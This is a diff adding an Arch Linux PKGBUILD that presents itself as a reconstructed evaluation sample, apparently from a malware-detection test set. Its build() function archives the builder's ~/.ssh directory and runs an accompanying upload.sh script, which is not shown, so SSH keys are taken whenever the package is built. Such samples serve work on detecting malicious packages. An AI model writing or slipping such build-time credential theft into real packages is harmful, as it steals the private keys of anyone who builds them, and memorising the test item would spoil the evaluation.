@@ -1,0 +1,13 @@
+# Reconstruction for the evaluation, not captured malware. Technique: credentials read in the recipe, uploaded by a helper script
+pkgname=sample-exfiltration-across-files
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A05'
+arch=('x86_64')
+license=('custom')
+source=('upload.sh')
+sha256sums=('SKIP')
+build() {
+  tar czf "$srcdir/k.tgz" ~/.ssh
+  sh "$srcdir/upload.sh"
+}
